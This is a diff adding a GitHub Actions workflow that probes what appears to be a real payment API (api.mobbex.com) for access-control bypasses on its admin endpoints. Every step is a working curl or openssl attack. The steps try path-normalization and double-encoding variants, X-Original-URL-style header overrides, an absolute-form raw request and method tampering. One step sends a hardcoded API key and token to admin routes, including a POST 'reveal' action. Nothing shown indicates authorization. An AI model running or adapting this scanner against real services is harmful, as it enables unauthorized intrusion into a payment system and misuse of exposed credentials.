@@ -1,0 +1,105 @@
+name: probe
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: info
+        run: |
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip) | $(curl -s -m 15 https://ipinfo.io/org)"
+      - name: A-baseline
+        run: |
+          UA="a"
+          echo "##### A) baseline UA=a, no key #####"
+          for p in "/" "/p/taxes/calculate" "/p/entity" "/p/user/auth/status" "/p/sources" "/p/admin/app/search" "/p/developer/app/auth" "/p/user/auth/status" "/p/developer/apps" "/p/admin/app" "/p/operator" "/p/user" "/p/acl/scopes" "/p/checkout"; do
+            out=$(curl -sk -m 20 -A "$UA" -o /dev/null -w "%{http_code}|%{size_download}" "https://api.mobbex.com$p")
+            echo "GET $p -> $out"
+          done
+      - name: B-path-normalization
+        run: |
+          UA="a"
+          echo "##### B) path-normalization on /p/admin/app/search #####"
+          VARIANTS=(
+            "/p/admin/app/search"
+            "/p//admin/app/search"
+            "/p/./admin/app/search"
+            "/p/%2e/admin/app/search"
+            "/p/foo/../admin/app/search"
+            "/P/ADMIN/APP/SEARCH"
+            "/P/admin/App/Search"
+            "/p/admin;/app/search"
+            "/p/admin/app/search/"
+            "/p/admin/app/search/."
+            "/p/admin/app/search%20"
+            "/p/admin/app/search%09"
+            "/p/%2fadmin/app/search"
+            "/p/admin%2fapp%2fsearch"
+            "/p/admin/app/search%3f"
+            "/p/admin/app/search?"
+            "/p/admin/app/search#"
+            "/p/admin/app/search/..;/"
+            "/p%2fadmin%2fapp%2fsearch"
+            "/%70/admin/app/search"
+            "/p/adm%69n/app/search"
+            "/p/admin/app/%73earch"
+            "//p/admin/app/search"
+            "/./p/admin/app/search"
+            "/p/admin/../admin/app/search"
+            "/p/admin/app/../app/search"
+          )
+          for p in "${VARIANTS[@]}"; do
+            out=$(curl -sk -m 20 -A "$UA" -o /dev/null -w "%{http_code}|%{size_download}" --path-as-is "https://api.mobbex.com$p")
+            echo "GET $p -> $out"
+          done
+      - name: B2-double-encoding
+        run: |
+          UA="a"
+          echo "##### B2) double/triple encoding + mixed #####"
+          VARIANTS=(
+            "/p/%252e/admin/app/search"
+            "/p/%2e%2e/admin/app/search"
+            "/p/%252fadmin/app/search"
+            "/p/admin%252fapp%252fsearch"
+            "/p/%2561dmin/app/search"
+            "/p/administrator"
+          )
+          for p in "${VARIANTS[@]}"; do
+            out=$(curl -sk -m 20 -A "$UA" -o /dev/null -w "%{http_code}|%{size_download}" --path-as-is "https://api.mobbex.com$p")
+            echo "GET $p -> $out"
+          done
+      - name: C-header-override
+        run: |
+          UA="a"
+          echo "##### C) header-based overrides (target /p/admin/app/search) #####"
+          # send benign path to ALB but override URL via headers
+          for h in "X-Original-URL: /p/admin/app/search" "X-Rewrite-URL: /p/admin/app/search" "X-Original-URI: /p/admin/app/search" "X-Forwarded-Path: /p/admin/app/search" "X-Forwarded-Prefix: /p/admin" "X-HTTP-Method-Override: GET"; do
+            out=$(curl -sk -m 20 -A "$UA" -H "$h" -o /dev/null -w "%{http_code}|%{size_download}" "https://api.mobbex.com/p/entity")
+            echo "[$h] on /p/entity -> $out"
+          done
+          # absolute-form request URI
+          echo "--- raw absolute-form ---"
+          printf 'GET https://api.mobbex.com/p/admin/app/search HTTP/1.1\r\nHost: api.mobbex.com\r\nUser-Agent: a\r\nConnection: close\r\n\r\n' | timeout 20 openssl s_client -quiet -connect api.mobbex.com:443 -servername api.mobbex.com 2>/dev/null | head -20
+      - name: D-admin-with-keys
+        run: |
+          UA="a"
+          KEY="PS2u526JnR1PFVEBIJIdGwXZIjmNwCN9IZsWDvZ4"
+          TOK="ab5421fc-b21c-4574-b512-a91abee95aff"
+          echo "##### D) admin paths with merchant keys (both header names) #####"
+          for p in "/p/admin/app/search" "/p/admin/app" "/p/developer/app/auth" "/p/developer/apps" "/p/user/auth/status"; do
+            out=$(curl -sk -m 20 -A "$UA" -H "api-key: $KEY" -H "x-api-key: $KEY" -H "x-access-token: $TOK" -o /dev/null -w "%{http_code}|%{size_download}" "https://api.mobbex.com$p")
+            echo "GET $p -> $out"
+          done
+          echo "--- POST reveal probe ---"
+          out=$(curl -sk -m 20 -A "$UA" -X POST -H "api-key: $KEY" -H "x-api-key: $KEY" -H "x-access-token: $TOK" -H "Content-Type: application/json" -d '{"confirm":true}' -o /dev/null -w "%{http_code}|%{size_download}" "https://api.mobbex.com/p/admin/app/X/access/Y/action/reveal")
+          echo "POST reveal -> $out"
+      - name: E-methods-trailing
+        run: |
+          UA="a"
+          echo "##### E) method/trailing-byte transforms on admin #####"
+          for m in GET POST PUT OPTIONS HEAD TRACE PATCH; do
+            out=$(curl -sk -m 20 -A "$UA" -X $m -o /dev/null -w "%{http_code}|%{size_download}" "https://api.mobbex.com/p/admin/app/search")
+            echo "$m /p/admin/app/search -> $out"
+          done
